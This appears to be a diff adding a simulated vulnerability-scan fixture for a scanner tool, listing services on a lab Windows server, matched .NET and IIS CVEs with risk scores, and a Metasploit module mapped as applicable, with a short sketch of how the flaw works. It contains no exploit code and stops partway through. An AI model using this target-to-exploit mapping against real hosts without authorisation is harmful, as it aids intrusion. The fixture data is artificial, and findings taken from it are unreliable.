@@ -1,0 +1,1159 @@
+{
+  "schema_version": "1.0",
+  "tool": {
+    "name": "ScopeProof",
+    "version": "1.0.0"
+  },
+  "scan_id": "demo-20261222T035222Z-f3eecd",
+  "generated_at": "2026-12-22T03:52:22Z",
+  "mode": "simulated",
+  "legal_notice": "ScopeProof is for authorized security testing only. You must own the target or have explicit, written permission to test it. Proof mode is check-gated, uses benign canary callbacks, and does not perform persistence, lateral movement, or post-exploitation.",
+  "authorization": {
+    "attested": true,
+    "scope": "single-host",
+    "exploit_opt_in": true,
+    "simulated": true,
+    "note": "Bundled fixture; no network traffic was generated."
+  },
+  "target": {
+    "input": "lab-win2025.corp.test",
+    "ip": "192.0.2.10",
+    "hostname": "lab-win2025.corp.test",
+    "os_hint": "Windows Server 2025 Datacenter"
+  },
+  "host": {
+    "hostname": "lab-win2025.corp.test",
+    "ip": "192.0.2.10",
+    "os_hint": "Windows Server 2025 Datacenter",
+    "platform": "windows",
+    "services": [
+      {
+        "port": 80,
+        "protocol": "tcp",
+        "state": "open",
+        "service": "http",
+        "product": "Microsoft IIS",
+        "version": "10.0",
+        "confidence": "high",
+        "method": "http",
+        "platform": "windows",
+        "banner": "Microsoft-IIS/10.0",
+        "evidence": [
+          "HTTP 200 OK",
+          "Server: Microsoft-IIS/10.0",
+          "X-Powered-By: ASP.NET",
+          "Title: IIS Windows Server"
+        ],
+        "tls": null,
+        "extra": {
+          "http_status": 200,
+          "title": "IIS Windows Server",
+          "server": "Microsoft-IIS/10.0",
+          "x_powered_by": "ASP.NET"
+        },
+        "cpes": [
+          {
+            "cpe": "cpe:2.3:a:microsoft:internet_information_services:10.0:*:*:*:*:*:*:*",
+            "role": "service",
+            "source": "fingerprint",
+            "confidence": "high"
+          },
+          {
+            "cpe": "cpe:2.3:o:microsoft:windows_server_2025:-:*:*:*:*:*:*:*",
+            "role": "os",
+            "source": "os_hint",
+            "confidence": "high"
+          },
+          {
+            "cpe": "cpe:2.3:a:microsoft:.net_framework:4.8.1:*:*:*:*:*:*:*",
+            "role": "stack",
+            "source": "inference",
+            "confidence": "medium"
+          }
+        ],
+        "cves": [
+          {
+            "id": "CVE-2026-142748",
+            "description": "Improper control of generation of code ('code injection') in .NET Framework allows an unauthorized attacker to execute code over a network.",
+            "published": "2026-12-08",
+            "cvss": 9.8,
+            "severity": "CRITICAL",
+            "vector": "CVSS:3.1/AV:N/AC:L/PR:N/UI:N/S:U/C:H/I:H/A:H",
+            "attack_vector": "NETWORK",
+            "cwe": [
+              "CWE-94"
+            ],
+            "applicability": "confirmed",
+            "confidence": "high",
+            "rationale": "Confirmed: NVD configuration 4 is satisfied with version-specific criteria for cpe:2.3:a:microsoft:.net_framework:4.8.1:*:*:*:*:*:*:*.",
+            "matched_cpes": [
+              "cpe:2.3:a:microsoft:.net_framework:4.8.1:*:*:*:*:*:*:*"
+            ],
+            "matched_configs": [
+              4
+            ],
+            "via": "context",
+            "kev": {
+              "date_added": "2026-12-09",
+              "due_date": "2026-12-12",
+              "vendor": "Microsoft",
+              "product": ".NET Framework",
+              "name": "Microsoft .NET Framework Code Injection Vulnerability",
+              "ransomware": "Known",
+              "description": "Microsoft .NET Framework contains a code injection vulnerability in the ASP.NET dynamic compilation pipeline that allows an unauthenticated attacker to execute arbitrary code via a specially crafted HTTP request path processed by an affected application.",
+              "source": "cisa-kev"
+            },
+            "epss": {
+              "epss": 0.9984,
+              "percentile": 0.99961,
+              "date": "2026-12-21"
+            },
+            "exploit_modules": [
+              {
+                "fullname": "exploit/windows/iis/iis_nemesiis",
+                "name": "Microsoft IIS ASP.NET Dynamic Compilation Code Injection (NemesIIS)",
+                "type": "exploit",
+                "rank": "Excellent",
+                "rank_code": 600,
+                "platform": "Windows",
+                "arch": "x86, x64, cmd",
+                "rport": 80,
+                "autofilter_ports": [
+                  80,
+                  8080,
+                  443,
+                  8000,
+                  8888,
+                  8880,
+                  8008,
+                  3000,
+                  8443
+                ],
+                "autofilter_services": [
+                  "http",
+                  "https"
+                ],
+                "targets": [
+                  "Automatic",
+                  "Windows Command"
+                ],
+                "check": true,
+                "disclosure_date": "2026-12-08",
+                "description": "This module exploits CVE-2026-142748, a code injection vulnerability (\"NemesIIS\", CWE-94, CVSS 9.8) in the ASP.NET dynamic compilation pipeline of the .NET Framework, fixed in the 2026-12-08 cumulative updates. Classic ASP.NET compiles each .aspx page on first request and writes the page's physical path into #ExternalSource(\"...\") pragmas in the generated source without escaping it. When the application uses legacy path handling -- the default unless it targets .NET Framework 4.6.2 or later -- the request URI is m…",
+                "references": [
+                  "CVE-2026-142748",
+                  "CWE-CWE-94",
+                  "URL-https://msrc.microsoft.com/update-guide/vulnerability/CVE-2026-142748",
+                  "URL-https://www.slcyber.io/research/nemesiis-writeup",
+                  "URL-https://www.vulncheck.com/blog/cve-2026-142748-nemesiis",
+                  "URL-https://github.com/dinosn/CVE-2026-142748",
+                  "URL-https://techcommunity.microsoft.com/blog/azurenetworksecurityblog/addressing-cve-2026-142748-upgrade-guidance-and-azure-waf-mitigations/4580359"
+                ],
+                "path": "modules/exploits/windows/iis/iis_nemesiis.rb",
+                "module_url": "https://github.com/rapid7/metasploit-framework/blob/master/modules/exploits/windows/iis/iis_nemesiis.rb",
+                "source": "metasploit",
+                "port_match": true,
+                "platform_match": "match",
+                "product_match": "match",
+                "applicability": "applicable",
+                "reasons": [
+                  "Port 80 matches module port/service filter",
+                  "Platform matches (windows)",
+                  "Module title/path references the detected product",
+                  "Module implements a safe check() routine"
+                ],
+                "score": 98,
+                "cve_applicability": "confirmed"
+              }
+            ],
+            "exploitdb": [],
+            "sources": [
+              "cisa-kev",
+              "epss",
+              "metasploit",
+              "nvd"
+            ],
+            "priority_score": 100.0,
+            "priority_label": "critical",
+            "risk_factors": [
+              "CISA KEV: known exploited in the wild",
+              "Metasploit exploit module applicable/likely",
+              "Confirmed by NVD CPE configuration",
+              "EPSS 99.8% (100.0th percentile)"
+            ],
+            "references": [
+              {
+                "url": "https://msrc.microsoft.com/update-guide/vulnerability/CVE-2026-142748",
+                "tags": [
+                  "Patch",
+                  "Vendor Advisory"
+                ]
+              },
+              {
+                "url": "https://nemesiis.org",
+                "tags": [
+                  "Third Party Advisory"
+                ]
+              },
+              {
+                "url": "https://www.aikido.dev/blog/nemesiis",
+                "tags": [
+                  "Third Party Advisory"
+                ]
+              },
+              {
+                "url": "https://www.huntress.com/blog/nemesiis-exploitation-iis-aspnet",
+                "tags": [
+                  "Mitigation",
+                  "Third Party Advisory"
+                ]
+              },
+              {
+                "url": "https://www.slcyber.io/research/nemesiis",
+                "tags": [
+                  "Third Party Advisory"
+                ]
+              },
+              {
+                "url": "https://cert-portal.siemens.com/productcert/html/ssa-135195.html",
+                "tags": [
+                  "Third Party Advisory"
+                ]
+              },
+              {
+                "url": "https://cert-portal.siemens.com/productcert/html/ssa-476645.html",
+                "tags": [
+                  "Broken Link"
+                ]
+              },
+              {
+                "url": "https://cert-portal.siemens.com/productcert/html/ssa-774070.html",
+                "tags": [
+                  "Third Party Advisory"
+                ]
+              }
+            ]
+          },
+          {
+            "id": "CVE-2024-29059",
+            "description": ".NET Framework Information Disclosure Vulnerability",
+            "published": "2024-03-23",
+            "cvss": 7.5,
+            "severity": "HIGH",
+            "vector": "CVSS:3.1/AV:N/AC:L/PR:N/UI:N/S:U/C:H/I:N/A:N",
+            "attack_vector": "NETWORK",
+            "cwe": [
+              "CWE-209"
+            ],
+            "applicability": "potential",
+            "confidence": "medium",
+            "rationale": "Partial match: the vulnerable component matches, but a required platform/context CPE (for example OS or runtime) was not confirmed.",
+            "matched_cpes": [],
+            "matched_configs": [],
+            "via": "context",
+            "kev": {
+              "date_added": "2025-02-04",
+              "due_date": "2025-02-25",
+              "vendor": "Microsoft",
+              "product": ".NET Framework",
+              "name": "Microsoft .NET Framework Information Disclosure Vulnerability",
+              "ransomware": "Unknown",
+              "description": "Microsoft .NET Framework contains an information disclosure vulnerability that exposes the ObjRef URI to an attacker, ultimately enabling remote code execution.",
+              "source": "cisa-kev"
+            },
+            "epss": {
+              "epss": 0.98624,
+              "percentile": 0.99924,
+              "date": "2026-12-21"
+            },
+            "exploit_modules": [],
+            "exploitdb": [],
+            "sources": [
+              "cisa-kev",
+              "epss",
+              "nvd"
+            ],
+            "priority_score": 76.9,
+            "priority_label": "high",
+            "risk_factors": [
+              "CISA KEV: known exploited in the wild",
+              "EPSS 98.6% (99.9th percentile)"
+            ],
+            "references": [
+              {
+                "url": "https://msrc.microsoft.com/update-guide/vulnerability/CVE-2024-29059",
+                "tags": [
+                  "Vendor Advisory"
+                ]
+              },
+              {
+                "url": "https://msrc.microsoft.com/update-guide/vulnerability/CVE-2024-29059",
+                "tags": [
+                  "Vendor Advisory"
+                ]
+              },
+              {
+                "url": "https://www.cisa.gov/known-exploited-vulnerabilities-catalog?field_cve=CVE-2024-29059",
+                "tags": [
+                  "US Government Resource"
+                ]
+              }
+            ]
+          },
+          {
+            "id": "CVE-2026-85363",
+            "description": "Integer overflow or wraparound in .NET Framework allows an unauthorized attacker to elevate privileges over a network.",
+            "published": "2026-10-13",
+            "cvss": 9.8,
+            "severity": "CRITICAL",
+            "vector": "CVSS:3.1/AV:N/AC:L/PR:N/UI:N/S:U/C:H/I:H/A:H",
+            "attack_vector": "NETWORK",
+            "cwe": [
+              "CWE-190"
+            ],
+            "applicability": "confirmed",
+            "confidence": "high",
+            "rationale": "Confirmed: NVD configuration 6 is satisfied with version-specific criteria for cpe:2.3:a:microsoft:.net_framework:4.8.1:*:*:*:*:*:*:*.",
+            "matched_cpes": [
+              "cpe:2.3:a:microsoft:.net_framework:4.8.1:*:*:*:*:*:*:*"
+            ],
+            "matched_configs": [
+              6
+            ],
+            "via": "context",
+            "kev": null,
+            "epss": {
+              "epss": 0.00841,
+              "percentile": 0.59726,
+              "date": "2026-12-21"
+            },
+            "exploit_modules": [],
+            "exploitdb": [],
+            "sources": [
+              "epss",
+              "nvd"
+            ],
+            "priority_score": 66.9,
+            "priority_label": "high",
+            "risk_factors": [
+              "Confirmed by NVD CPE configuration",
+              "EPSS 0.8% (59.7th percentile)"
+            ],
+            "references": [
+              {
+                "url": "https://msrc.microsoft.com/update-guide/vulnerability/CVE-2026-85363",
+                "tags": [
+                  "Vendor Advisory",
+                  "Patch"
+                ]
+              }
+            ]
+          },
+          {
+            "id": "CVE-2026-47304",
+            "description": "Improper verification of cryptographic signature in .NET allows an unauthorized attacker to bypass a security feature over a network.",
+            "published": "2026-07-14",
+            "cvss": 9.8,
+            "severity": "CRITICAL",
+            "vector": "CVSS:3.1/AV:N/AC:L/PR:N/UI:N/S:U/C:H/I:H/A:H",
+            "attack_vector": "NETWORK",
+            "cwe": [
+              "CWE-345",
+              "CWE-347"
+            ],
+            "applicability": "confirmed",
+            "confidence": "high",
+            "rationale": "Confirmed: NVD configuration 3 is satisfied with version-specific criteria for cpe:2.3:a:microsoft:.net_framework:4.8.1:*:*:*:*:*:*:*.",
+            "matched_cpes": [
+              "cpe:2.3:a:microsoft:.net_framework:4.8.1:*:*:*:*:*:*:*"
+            ],
+            "matched_configs": [
+              3
+            ],
+            "via": "context",
+            "kev": null,
+            "epss": {
+              "epss": 0.00267,
+              "percentile": 0.19608,
+              "date": "2026-12-21"
+            },
+            "exploit_modules": [],
+            "exploitdb": [],
+            "sources": [
+              "epss",
+              "nvd"
+            ],
+            "priority_score": 66.8,
+            "priority_label": "high",
+            "risk_factors": [
+              "Confirmed by NVD CPE configuration",
+              "EPSS 0.3% (19.6th percentile)"
+            ],
+            "references": [
+              {
+                "url": "https://msrc.microsoft.com/update-guide/vulnerability/CVE-2026-47304",
+                "tags": [
+                  "Patch",
+                  "Vendor Advisory"
+                ]
+              }
+            ]
+          },
+          {
+            "id": "CVE-2026-96224",
+            "description": "Out-of-bounds write in .NET allows an unauthorized attacker to execute code over a network.",
+            "published": "2026-10-13",
+            "cvss": 8.8,
+            "severity": "HIGH",
+            "vector": "CVSS:3.1/AV:N/AC:L/PR:N/UI:R/S:U/C:H/I:H/A:H",
+            "attack_vector": "NETWORK",
+            "cwe": [
+              "CWE-787"
+            ],
+            "applicability": "confirmed",
+            "confidence": "high",
+            "rationale": "Confirmed: NVD configuration 5 is satisfied with version-specific criteria for cpe:2.3:a:microsoft:.net_framework:4.8.1:*:*:*:*:*:*:*.",
+            "matched_cpes": [
+              "cpe:2.3:a:microsoft:.net_framework:4.8.1:*:*:*:*:*:*:*"
+            ],
+            "matched_configs": [
+              5
+            ],
+            "via": "context",
+            "kev": null,
+            "epss": {
+              "epss": 0.00743,
+              "percentile": 0.56508,
+              "date": "2026-12-21"
+            },
+            "exploit_modules": [],
+            "exploitdb": [],
+            "sources": [
+              "epss",
+              "nvd"
+            ],
+            "priority_score": 60.9,
+            "priority_label": "high",
+            "risk_factors": [
+              "Confirmed by NVD CPE configuration",
+              "EPSS 0.7% (56.5th percentile)"
+            ],
+            "references": [
+              {
+                "url": "https://msrc.microsoft.com/update-guide/vulnerability/CVE-2026-96224",
+                "tags": [
+                  "Vendor Advisory",
+                  "Patch"
+                ]
+              }
+            ]
+          },
+          {
+            "id": "CVE-2026-84008",
+            "description": "Inefficient algorithmic complexity in .NET allows an unauthorized attacker to deny service over a network.",
+            "published": "2026-10-13",
+            "cvss": 7.5,
+            "severity": "HIGH",
+            "vector": "CVSS:3.1/AV:N/AC:L/PR:N/UI:N/S:U/C:N/I:N/A:H",
+            "attack_vector": "NETWORK",
+            "cwe": [
+              "CWE-407"
+            ],
+            "applicability": "confirmed",
+            "confidence": "high",
+            "rationale": "Confirmed: NVD configuration 5 is satisfied with version-specific criteria for cpe:2.3:a:microsoft:.net_framework:4.8.1:*:*:*:*:*:*:*.",
+            "matched_cpes": [
+              "cpe:2.3:a:microsoft:.net_framework:4.8.1:*:*:*:*:*:*:*"
+            ],
+            "matched_configs": [
+              5
+            ],
+            "via": "context",
+            "kev": null,
+            "epss": {
+              "epss": 0.00969,
+              "percentile": 0.63686,
+              "date": "2026-12-21"
+            },
+            "exploit_modules": [],
+            "exploitdb": [],
+            "sources": [
+              "epss",
+              "nvd"
+            ],
+            "priority_score": 53.1,
+            "priority_label": "medium",
+            "risk_factors": [
+              "Confirmed by NVD CPE configuration",
+              "EPSS 1.0% (63.7th percentile)"
+            ],
+            "references": [
+              {
+                "url": "https://msrc.microsoft.com/update-guide/vulnerability/CVE-2026-84008",
+                "tags": [
+                  "Vendor Advisory"
+                ]
+              }
+            ]
+          },
+          {
+            "id": "CVE-2026-96958",
+            "description": "Inefficient algorithmic complexity in .NET allows an unauthorized attacker to deny service over a network.",
+            "published": "2026-10-13",
+            "cvss": 7.5,
+            "severity": "HIGH",
+            "vector": "CVSS:3.1/AV:N/AC:L/PR:N/UI:N/S:U/C:N/I:N/A:H",
+            "attack_vector": "NETWORK",
+            "cwe": [
+              "CWE-407"
+            ],
+            "applicability": "confirmed",
+            "confidence": "high",
+            "rationale": "Confirmed: NVD configuration 4 is satisfied with version-specific criteria for cpe:2.3:a:microsoft:.net_framework:4.8.1:*:*:*:*:*:*:*.",
+            "matched_cpes": [
+              "cpe:2.3:a:microsoft:.net_framework:4.8.1:*:*:*:*:*:*:*"
+            ],
+            "matched_configs": [
+              4
+            ],
+            "via": "context",
+            "kev": null,
+            "epss": {
+              "epss": 0.01203,
+              "percentile": 0.69888,
+              "date": "2026-12-21"
+            },
+            "exploit_modules": [],
+            "exploitdb": [],
+            "sources": [
+              "epss",
+              "nvd"
+            ],
+            "priority_score": 53.1,
+            "priority_label": "medium",
+            "risk_factors": [
+              "Confirmed by NVD CPE configuration",
+              "EPSS 1.2% (69.9th percentile)"
+            ],
+            "references": [
+              {
+                "url": "https://msrc.microsoft.com/update-guide/vulnerability/CVE-2026-96958",
+                "tags": [
+                  "Vendor Advisory"
+                ]
+              }
+            ]
+          },
+          {
+            "id": "CVE-2026-96959",
+            "description": "Allocation of resources without limits or throttling in .NET allows an unauthorized attacker to deny service over a network.",
+            "published": "2026-10-13",
+            "cvss": 7.5,
+            "severity": "HIGH",
+            "vector": "CVSS:3.1/AV:N/AC:L/PR:N/UI:N/S:U/C:N/I:N/A:H",
+            "attack_vector": "NETWORK",
+            "cwe": [
+              "CWE-770"
+            ],
+            "applicability": "confirmed",
+            "confidence": "high",
+            "rationale": "Confirmed: NVD configuration 4 is satisfied with version-specific criteria for cpe:2.3:a:microsoft:.net_framework:4.8.1:*:*:*:*:*:*:*.",
+            "matched_cpes": [
+              "cpe:2.3:a:microsoft:.net_framework:4.8.1:*:*:*:*:*:*:*"
+            ],
+            "matched_configs": [
+              4
+            ],
+            "via": "context",
+            "kev": null,
+            "epss": {
+              "epss": 0.00969,
+              "percentile": 0.63685,
+              "date": "2026-12-21"
+            },
+            "exploit_modules": [],
+            "exploitdb": [],
+            "sources": [
+              "epss",
+              "nvd"
+            ],
+            "priority_score": 53.1,
+            "priority_label": "medium",
+            "risk_factors": [
+              "Confirmed by NVD CPE configuration",
+              "EPSS 1.0% (63.7th percentile)"
+            ],
+            "references": [
+              {
+                "url": "https://msrc.microsoft.com/update-guide/vulnerability/CVE-2026-96959",
+                "tags": [
+                  "Vendor Advisory"
+                ]
+              }
+            ]
+          },
+          {
+            "id": "CVE-2026-96960",
+            "description": "Asymmetric resource consumption (amplification) in .NET allows an unauthorized attacker to deny service over a network.",
+            "published": "2026-10-13",
+            "cvss": 7.5,
+            "severity": "HIGH",
+            "vector": "CVSS:3.1/AV:N/AC:L/PR:N/UI:N/S:U/C:N/I:N/A:H",
+            "attack_vector": "NETWORK",
+            "cwe": [
+              "CWE-405"
+            ],
+            "applicability": "confirmed",
+            "confidence": "high",
+            "rationale": "Confirmed: NVD configuration 4 is satisfied with version-specific criteria for cpe:2.3:a:microsoft:.net_framework:4.8.1:*:*:*:*:*:*:*.",
+            "matched_cpes": [
+              "cpe:2.3:a:microsoft:.net_framework:4.8.1:*:*:*:*:*:*:*"
+            ],
+            "matched_configs": [
+              4
+            ],
+            "via": "context",
+            "kev": null,
+            "epss": {
+              "epss": 0.01203,
+              "percentile": 0.69888,
+              "date": "2026-12-21"
+            },
+            "exploit_modules": [],
+            "exploitdb": [],
+            "sources": [
+              "epss",
+              "nvd"
+            ],
+            "priority_score": 53.1,
+            "priority_label": "medium",
+            "risk_factors": [
+              "Confirmed by NVD CPE configuration",
+              "EPSS 1.2% (69.9th percentile)"
+            ],
+            "references": [
+              {
+                "url": "https://msrc.microsoft.com/update-guide/vulnerability/CVE-2026-96960",
+                "tags": [
+                  "Vendor Advisory"
+                ]
+              }
+            ]
+          },
+          {
+            "id": "CVE-2026-97788",
+            "description": "Observable discrepancy in Active Directory Federation Services (AD FS) allows an unauthorized attacker to disclose information over a network.",
+            "published": "2026-10-13",
+            "cvss": 7.5,
+            "severity": "HIGH",
+            "vector": "CVSS:3.1/AV:N/AC:L/PR:N/UI:N/S:U/C:H/I:N/A:N",
+            "attack_vector": "NETWORK",
+            "cwe": [
+              "CWE-203"
+            ],
+            "applicability": "confirmed",
+            "confidence": "high",
+            "rationale": "Confirmed: NVD configuration 4 is satisfied with version-specific criteria for cpe:2.3:a:microsoft:.net_framework:4.8.1:*:*:*:*:*:*:*.",
+            "matched_cpes": [
+              "cpe:2.3:a:microsoft:.net_framework:4.8.1:*:*:*:*:*:*:*"
+            ],
+            "matched_configs": [
+              4
+            ],
+            "via": "context",
+            "kev": null,
+            "epss": {
+              "epss": 0.00876,
+              "percentile": 0.60823,
+              "date": "2026-12-21"
+            },
+            "exploit_modules": [],
+            "exploitdb": [],
+            "sources": [
+              "epss",
+              "nvd"
+            ],
+            "priority_score": 53.1,
+            "priority_label": "medium",
+            "risk_factors": [
+              "Confirmed by NVD CPE configuration",
+              "EPSS 0.9% (60.8th percentile)"
+            ],
+            "references": [
+              {
+                "url": "https://msrc.microsoft.com/update-guide/vulnerability/CVE-2026-97788",
+                "tags": [
+                  "Vendor Advisory"
+                ]
+              }
+            ]
+          },
+          {
+            "id": "CVE-2026-97801",
+            "description": "Improper validation of specified type of input in .NET Framework allows an unauthorized attacker to perform tampering over a network.",
+            "published": "2026-10-13",
+            "cvss": 7.5,
+            "severity": "HIGH",
+            "vector": "CVSS:3.1/AV:N/AC:L/PR:N/UI:N/S:U/C:N/I:H/A:N",
+            "attack_vector": "NETWORK",
+            "cwe": [
+              "CWE-1287"
+            ],
+            "applicability": "confirmed",
+            "confidence": "high",
+            "rationale": "Confirmed: NVD configuration 3 is satisfied with version-specific criteria for cpe:2.3:a:microsoft:.net_framework:4.8.1:*:*:*:*:*:*:*.",
+            "matched_cpes": [
+              "cpe:2.3:a:microsoft:.net_framework:4.8.1:*:*:*:*:*:*:*"
+            ],
+            "matched_configs": [
+              3
+            ],
+            "via": "context",
+            "kev": null,
+            "epss": {
+              "epss": 0.00718,
+              "percentile": 0.55605,
+              "date": "2026-12-21"
+            },
+            "exploit_modules": [],
+            "exploitdb": [],
+            "sources": [
+              "epss",
+              "nvd"
+            ],
+            "priority_score": 53.1,
+            "priority_label": "medium",
+            "risk_factors": [
+              "Confirmed by NVD CPE configuration",
+              "EPSS 0.7% (55.6th percentile)"
+            ],
+            "references": [
+              {
+                "url": "https://msrc.microsoft.com/update-guide/vulnerability/CVE-2026-97801",
+                "tags": [
+                  "Vendor Advisory"
+                ]
+              }
+            ]
+          },
+          {
+            "id": "CVE-2026-96222",
+            "description": "Improper certificate validation in Active Directory Federation Services (AD FS) allows an unauthorized attacker to perform spoofing over a network.",
+            "published": "2026-10-13",
+            "cvss": 7.4,
+            "severity": "HIGH",
+            "vector": "CVSS:3.1/AV:N/AC:H/PR:N/UI:N/S:U/C:H/I:H/A:N",
+            "attack_vector": "NETWORK",
+            "cwe": [
+              "CWE-295"
+            ],
+            "applicability": "confirmed",
+            "confidence": "high",
+            "rationale": "Confirmed: NVD configuration 7 is satisfied with version-specific criteria for cpe:2.3:a:microsoft:.net_framework:4.8.1:*:*:*:*:*:*:*.",
+            "matched_cpes": [
+              "cpe:2.3:a:microsoft:.net_framework:4.8.1:*:*:*:*:*:*:*"
+            ],
+            "matched_configs": [
+              7
+            ],
+            "via": "context",
+            "kev": null,
+            "epss": {
+              "epss": 0.00586,
+              "percentile": 0.49607,
+              "date": "2026-12-21"
+            },
+            "exploit_modules": [],
+            "exploitdb": [],
+            "sources": [
+              "epss",
+              "nvd"
+            ],
+            "priority_score": 52.5,
+            "priority_label": "medium",
+            "risk_factors": [
+              "Confirmed by NVD CPE configuration",
+              "EPSS 0.6% (49.6th percentile)"
+            ],
+            "references": [
+              {
+                "url": "https://msrc.microsoft.com/update-guide/vulnerability/CVE-2026-96222",
+                "tags": [
+                  "Vendor Advisory"
+                ]
+              }
+            ]
+          }
+        ],
+        "exploit_modules": [
+          {
+            "fullname": "exploit/windows/iis/iis_nemesiis",
+            "name": "Microsoft IIS ASP.NET Dynamic Compilation Code Injection (NemesIIS)",
+            "type": "exploit",
+            "rank": "Excellent",
+            "rank_code": 600,
+            "platform": "Windows",
+            "arch": "x86, x64, cmd",
+            "rport": 80,
+            "autofilter_ports": [
+              80,
+              8080,
+              443,
+              8000,
+              8888,
+              8880,
+              8008,
+              3000,
+              8443
+            ],
+            "autofilter_services": [
+              "http",
+              "https"
+            ],
+            "targets": [
+              "Automatic",
+              "Windows Command"
+            ],
+            "check": true,
+            "disclosure_date": "2026-12-08",
+            "description": "This module exploits CVE-2026-142748, a code injection vulnerability (\"NemesIIS\", CWE-94, CVSS 9.8) in the ASP.NET dynamic compilation pipeline of the .NET Framework, fixed in the 2026-12-08 cumulative updates. Classic ASP.NET compiles each .aspx page on first request and writes the page's physical path into #ExternalSource(\"...\") pragmas in the generated source without escaping it. When the application uses legacy path handling -- the default unless it targets .NET Framework 4.6.2 or later -- the request URI is m…",
+            "references": [
+              "CVE-2026-142748",
+              "CWE-CWE-94",
+              "URL-https://msrc.microsoft.com/update-guide/vulnerability/CVE-2026-142748",
+              "URL-https://www.slcyber.io/research/nemesiis-writeup",
+              "URL-https://www.vulncheck.com/blog/cve-2026-142748-nemesiis",
+              "URL-https://github.com/dinosn/CVE-2026-142748",
+              "URL-https://techcommunity.microsoft.com/blog/azurenetworksecurityblog/addressing-cve-2026-142748-upgrade-guidance-and-azure-waf-mitigations/4580359"
+            ],
+            "path": "modules/exploits/windows/iis/iis_nemesiis.rb",
+            "module_url": "https://github.com/rapid7/metasploit-framework/blob/master/modules/exploits/windows/iis/iis_nemesiis.rb",
+            "source": "metasploit",
+            "port_match": true,
+            "platform_match": "match",
+            "product_match": "match",
+            "applicability": "applicable",
+            "reasons": [
+              "Port 80 matches module port/service filter",
+              "Platform matches (windows)",
+              "Module title/path references the detected product",
+              "Module implements a safe check() routine"
+            ],
+            "score": 98,
+            "cve_applicability": "confirmed",
+            "cve": "CVE-2026-142748"
+          }
+        ],
+        "excluded_cves": [
+          {
+            "id": "CVE-2020-0646",
+            "cvss": 9.8,
+            "severity": "CRITICAL",
+            "kev": true,
+            "module_count": 1,
+            "reason": "Not applicable: version/platform mismatch. NVD criteria target microsoft:.net_framework:3.0, microsoft:.net_framework:3.5, microsoft:.net_framework:4.6.2, microsoft:.net_framework:4.7 (+7 more); detected microsoft:internet_information_services:10.0, microsoft:windows_server_2025:-, microsoft:.net_framework:4.8.1.",
+            "description": "A remote code execution vulnerability exists when the Microsoft .NET Framework fails to validate input properly, aka '.NET Framework Remote Code Execution Injection Vulnerability'."
+          },
+          {
+            "id": "CVE-2014-0257",
+            "cvss": 9.3,
+            "severity": "CRITICAL",
+            "kev": false,
+            "module_count": 1,
+            "reason": "Not applicable: version/platform mismatch. NVD criteria target microsoft:.net_framework:1.0, microsoft:.net_framework:1.1, microsoft:.net_framework:2.0, microsoft:.net_framework:3.5 (+4 more); detected microsoft:internet_information_services:10.0, microsoft:windows_server_2025:-, microsoft:.net_framework:4.8.1.",
+            "description": "Microsoft .NET Framework 1.0 SP3, 1.1 SP1, 2.0 SP2, 3.5, 3.5.1, 4, 4.5, and 4.5.1 does not properly determine whether it is safe to execute a method, which allows remote attackers to execute arbitrary code via (1) a crafted web site or (2) a crafted .NET Framework application that exposes a COM server endpoint, aka \"T…"
+          },
+          {
+            "id": "CVE-2017-7269",
+            "cvss": 9.8,
+            "severity": "CRITICAL",
+            "kev": true,
+            "module_count": 1,
+            "reason": "Not applicable: version/platform mismatch. NVD criteria target microsoft:internet_information_services:6.0; detected microsoft:internet_information_services:10.0, microsoft:windows_server_2025:-, microsoft:.net_framework:4.8.1.",
+            "description": "Buffer overflow in the ScStoragePathFromUrl function in the WebDAV service in Internet Information Services (IIS) 6.0 in Microsoft Windows Server 2003 R2 allows remote attackers to execute arbitrary code via a long header beginning with \"If: <http://\" in a PROPFIND request, as exploited in the wild in July or August 2…"
+          },
+          {
+            "id": "CVE-2010-3972",
+            "cvss": 10.0,
+            "severity": "CRITICAL",
+            "kev": false,
+            "module_count": 1,
+            "reason": "Not applicable: version/platform mismatch. NVD criteria target microsoft:internet_information_services:7.5; detected microsoft:internet_information_services:10.0, microsoft:windows_server_2025:-, microsoft:.net_framework:4.8.1.",
+            "description": "Heap-based buffer overflow in the TELNET_STREAM_CONTEXT::OnSendData function in ftpsvc.dll in Microsoft FTP Service 7.0 and 7.5 for Internet Information Services (IIS) 7.0, and IIS 7.5, allows remote attackers to execute arbitrary code or cause a denial of service (daemon crash) via a crafted FTP command, aka \"IIS FTP…"
+          },
+          {
+            "id": "CVE-2009-1122",
+            "cvss": 7.5,
+            "severity": "HIGH",
+            "kev": false,
+            "module_count": 2,
+            "reason": "Not applicable: version/platform mismatch. NVD criteria target microsoft:internet_information_services:5.0; detected microsoft:internet_information_services:10.0, microsoft:windows_server_2025:-, microsoft:.net_framework:4.8.1.",
+            "description": "The WebDAV extension in Microsoft Internet Information Services (IIS) 5.0 on Windows 2000 SP4 does not properly decode URLs, which allows remote attackers to bypass authentication, and possibly read or create files, via a crafted HTTP request, aka \"IIS 5.0 WebDAV Authentication Bypass Vulnerability,\" a different vulne…"
+          }
+        ],
+        "excluded_count": 5,
+        "risk_score": 100.0,
+        "risk_label": "critical",
+        "notes": [
+          "Runtime stack CPE (cpe:2.3:a:microsoft:.net_framework:4.8.1:*:*:*:*:*:*:*) is inferred from the OS hint, not directly fingerprinted."
+        ]
+      },
+      {
+        "port": 445,
+        "protocol": "tcp",
+        "state": "open",
+        "service": "smb",
+        "product": "Microsoft SMB",
+        "version": "",
+        "confidence": "medium",
+        "method": "smb-negotiate",
+        "platform": "windows",
+        "banner": "SMB negotiate response (SMB2/3)",
+        "evidence": [
+          "SMB2 negotiate response",
+          "SMB dialect 3.1.1 supported"
+        ],
+        "tls": null,
+        "extra": {
+          "dialect": "3.1.1"
+        },
+        "cpes": [
+          {
+            "cpe": "cpe:2.3:o:microsoft:windows_server_2025:-:*:*:*:*:*:*:*",
+            "role": "os",
+            "source": "os_hint",
+            "confidence": "high"
+          }
+        ],
+        "cves": [],
+        "exploit_modules": [],
+        "excluded_cves": [],
+        "excluded_count": 0,
+        "risk_score": 0.0,
+        "risk_label": "none",
+        "notes": []
+      },
+      {
+        "port": 3389,
+        "protocol": "tcp",
+        "state": "open",
+        "service": "rdp",
+        "product": "Microsoft RDP",
+        "version": "",
+        "confidence": "medium",
+        "method": "rdp-negotiate",
+        "platform": "windows",
+        "banner": "RDP negotiation response (X.224)",
+        "evidence": [
+          "X.224 connection confirm",
+          "RDP negotiation response"
+        ],
+        "tls": null,
+        "extra": {},
+        "cpes": [
+          {
+            "cpe": "cpe:2.3:o:microsoft:windows_server_2025:-:*:*:*:*:*:*:*",
+            "role": "os",
+            "source": "os_hint",
+            "confidence": "high"
+          }
+        ],
+        "cves": [],
